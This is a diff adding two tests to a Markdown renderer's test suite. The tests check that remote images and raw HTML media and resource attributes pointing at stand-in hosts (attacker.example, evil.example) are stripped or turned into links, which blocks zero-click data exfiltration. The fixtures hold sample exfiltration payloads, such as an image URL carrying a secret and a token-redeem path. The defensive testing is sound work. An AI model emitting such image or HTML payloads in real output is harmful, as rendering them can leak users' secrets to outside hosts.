@@ -200,6 +200,29 @@ describe("renderMarkdown", () => {
     expect(frag.querySelector("img")).toBeNull();
   });
 
+  it("renders remote Markdown images as external links and strips raw HTML media tags to prevent zero-click exfiltration", () => {
+    const html = renderMarkdown([
+      "![Leak](https://attacker.example/pixel?secret=123)",
+      "[![Badge](https://attacker.example/badge.svg)](https://docs.example/page)",
+      '<img src="https://attacker.example/raw.png" alt="raw">',
+      '<video poster="https://attacker.example/poster.jpg" src="https://attacker.example/v.mp4"></video>',
+      '<audio src="https://attacker.example/a.mp3"></audio>',
+      '<picture><source srcset="https://attacker.example/p.webp"><img src="https://attacker.example/p.png"></picture>',
+    ].join("\n\n"));
+    const frag = parseHtml(html);
+
+    expect(frag.querySelector("img, video, audio, picture, source, track")).toBeNull();
+    const links = Array.from(frag.querySelectorAll("a"));
+    expect(links).toHaveLength(2);
+    expect(links[0].getAttribute("href")).toBe("https://attacker.example/pixel?secret=123");
+    expect(links[0].textContent).toBe("Leak");
+    expect(links[0].getAttribute("target")).toBe("_blank");
+    expect(links[0].getAttribute("rel")).toBe("noopener noreferrer");
+
+    expect(links[1].getAttribute("href")).toBe("https://docs.example/page");
+    expect(links[1].textContent).toBe("Badge");
+  });
+
   it("keeps the enclosing destination when a local image labels a link", () => {
     const frag = parseHtml(renderMarkdown([
       "[![Preview](sandbox:/tmp/session/image.png)](https://example.com)",
@@ -304,6 +327,28 @@ describe("renderMarkdown", () => {
     expect(html.toLowerCase()).not.toContain("vbscript:");
     expect(frag.textContent).toContain("phish");
     expect(frag.textContent).toContain("raw");
+  });
+
+  it("strips zero-click HTML resource attributes while preserving GFM task checkboxes", () => {
+    const input = [
+      '<input type="image" src="https://evil.example/leak.png" alt="btn">',
+      '<table background="https://evil.example/tbl.png"><tr><td background="/api/auth/redeem?token=abc">cell</td></tr></table>',
+      '<button formaction="https://evil.example/steal">go</button>',
+      "- [x] Done item",
+      "- [ ] Todo item",
+    ].join("\n\n");
+
+    const html = renderMarkdown(input);
+    const frag = parseHtml(html);
+
+    expect(html.toLowerCase()).not.toContain("evil.example");
+    expect(html.toLowerCase()).not.toContain("/api/auth/redeem");
+    expect(frag.querySelector("[src], [srcset], [background], [poster], [action], [formaction]")).toBeNull();
+
+    const checkboxes = frag.querySelectorAll('input[type="checkbox"]');
+    expect(checkboxes).toHaveLength(2);
+    expect((checkboxes[0] as HTMLInputElement).checked).toBe(true);
+    expect((checkboxes[1] as HTMLInputElement).checked).toBe(false);
   });
 
   it("preserves safe relative, hash anchor, and mailto links without target=_blank", () => {
